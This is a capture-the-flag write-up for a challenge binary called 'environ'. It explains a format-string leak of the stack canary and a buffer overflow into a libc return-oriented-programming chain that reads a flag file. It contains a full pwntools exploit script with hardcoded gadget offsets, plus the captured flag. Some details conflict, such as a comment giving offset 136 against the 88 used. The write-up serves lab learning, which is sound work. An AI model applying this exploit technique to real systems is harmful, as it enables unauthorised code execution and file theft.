@@ -1,0 +1,113 @@
+# Bonus05 — Environ (Format String Canary Leak & ROP, New Offset)
+
+## 1. Vulnerability & Binary Analysis
+
+The `environ` binary follows the exact same vulnerability profile as `sendai` (Bonus03): a **Format String** bug used to leak the stack canary, paired with a **Stack Buffer Overflow** leading into a ROP chain.
+
+The mitigations remain identical to Bonus03:
+
+* **Canary found:** A randomized stack canary protects the saved RIP.
+* **NX Enabled:** The stack is non-executable.
+* **PIE Enabled:** The binary's own addresses are randomized per run, so scratch buffers are still addressed relative to the running binary (`0x555555558220` / `0x555555558250`), while `libc` stays fixed at `0x7ffff7c00000`.
+
+The only real difference from Bonus03 is the **buffer offset** to the canary: it's now **88 bytes** instead of 136, and the leak is read from the **15th stack slot** (`%15$p`) rather than the 33rd.
+
+## 2. Exploitation Strategy (Canary Leak + ROP)
+
+Since the mechanics match Bonus03/3jane exactly aside from the offset, the same two-stage strategy applies:
+
+1. **Leak the canary:** Send `%15$p` to read the 15th stack slot, which holds the 64-bit randomized canary for this run. The program echoes it back after the `[ENVIRON] Resolving ` prompt, from which it's parsed out.
+2. **Build the overflow payload:** Pad with exactly **88 bytes** to reach the canary, replay the leaked canary value to pass the stack-smashing check, add a saved-RBP placeholder, then overwrite the saved RIP with the ROP chain.
+3. **Execute the ROP chain:** The same `read` → `open` → `read` → `write` sequence as the other canary/PIE levels, built from `libc` gadgets (`base + offset`) and using PIE-relative scratch addresses:
+   1. **`read(0, scratch1, 23)`** — read the target file path into the first scratch buffer.
+   2. **`open(scratch1, O_RDONLY)`** — open the file, returning a file descriptor.
+   3. **`read(fd, scratch2, 32)`** — read the file's contents (the flag) into the second scratch buffer.
+   4. **`write(1, scratch2, 32)`** — write the flag to standard output.
+
+## 3. Exploit Script
+
+```python
+from pwn import *
+
+context.terminal=["tmux","new-window"]
+
+p=process('./environ')
+
+#canary offset  136 +canary + rbp +rip
+
+
+
+p.recv()
+p.sendline(b'%15$p')
+
+p.recvuntil(b"[ENVIRON] Resolving ")
+canary = int(p.recvline().strip(), 16)
+print("canary =", hex(canary))
+
+p.recv()
+base=0x7ffff7c00000
+#payload =p64(0x7fffffffe080)
+payload = 88*b'a'
+payload += p64(canary)
+payload+= p64(base)
+payload+= p64(base+0x00000000001a13b4)
+payload+=p64(23)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(0)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0x555555558220)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(0)
+payload+=p64(base+0x0000000000099096)
+
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(0x555555558220)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(2)
+payload+=p64(base+0x0000000000099096)
+
+
+
+payload+= p64(base+0x00000000001a13b4)
+payload+=p64(32)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(3)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0x555555558250)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(0)
+payload+=p64(base+0x0000000000099096)
+
+
+#payload+= p64(base+0x00000000001a13b4)
+#payload+=p64(32)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(1)
+#payload+=p64(base+ 0x0000000000110b7d)
+#payload+=p64(0x404120)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(1)
+payload+=p64(base+0x0000000000099096)
+#gdb.attach(p,gdbscript='''b *handle_command+788''')
+
+p.sendline(payload)
+
+p.interactive()
+```
+
+### Payload Breakdown
+
+| Offset | Content | Purpose |
+|---|---|---|
+| `0x00` – `0x57` (88 bytes) | `b'a' * 88` | Padding to reach the stack canary at its new offset |
+| after padding | `p64(canary)` | Leaked canary value (from `%15$p`), replayed to pass the stack-smashing check |
+| next 8 bytes | `p64(base)` | Saved-RBP placeholder |
+| remainder | ROP chain (`libc` gadgets, all `base + offset`) | Four-stage `read` → `open` → `read` → `write` sequence using PIE-relative scratch addresses `0x555555558220` / `0x555555558250` |
+
+## 4. Flag Retrieval
+
+Leaking the canary from the new 15th-slot offset, replaying it past the 88-byte padding, and chaining the same `libc` gadgets as the other canary/PIE levels opens and reads the target password file, writing it to standard output.
+
+**Flag Captured:** `nvazef2rudbey6zmn8pe6kqzpjufcigw`
